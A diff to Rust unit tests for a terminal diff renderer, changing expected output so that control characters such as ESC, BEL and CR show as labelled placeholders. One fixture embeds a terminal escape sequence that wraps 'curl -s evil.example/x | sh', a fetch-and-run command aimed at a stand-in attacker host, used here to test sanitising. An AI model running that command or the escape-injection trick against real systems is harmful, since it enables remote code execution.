@@ -397,10 +397,10 @@ mod tests {
         ] {
             let text = text_of(&lines).join("\n");
             assert!(
-                text.contains("\\u{1B}]; curl -s evil.example/x | sh; \\u{7}"),
+                text.contains("[U+001B ESC]]; curl -s evil.example/x | sh; [U+0007 BEL]"),
                 "{text}"
             );
-            assert!(text.contains("next \\u{1B}_ never ends"), "{text}");
+            assert!(text.contains("next [U+001B ESC]_ never ends"), "{text}");
             assert!(!text.contains(['\u{1b}', '\u{7}']), "{text:?}");
         }
     }
@@ -416,11 +416,11 @@ mod tests {
         let text = text_of(&render_diff(old, new, 80, &theme, "")).join("\n");
         assert!(text.contains("beta") && text.contains("BETA"), "{text}");
         assert!(text.contains("日本語 wide"), "{text}");
-        assert_eq!(text.matches("\\u{D}").count(), 1, "{text}");
-        assert!(text.contains(" 4 + gam\\u{D}ma"), "{text}");
+        assert_eq!(text.matches("[U+000D CR]").count(), 1, "{text}");
+        assert!(text.contains(" 4 + gam[U+000D CR]ma"), "{text}");
         let added = text_of(&render_added(new, 80, &theme, "", 10)).join("\n");
-        assert_eq!(added.matches("\\u{D}").count(), 1, "{added}");
-        assert!(added.contains("gam\\u{D}ma"), "{added}");
+        assert_eq!(added.matches("[U+000D CR]").count(), 1, "{added}");
+        assert!(added.contains("gam[U+000D CR]ma"), "{added}");
     }
 
     /// A changed line's tabs reach their stops, counted from the line's text,
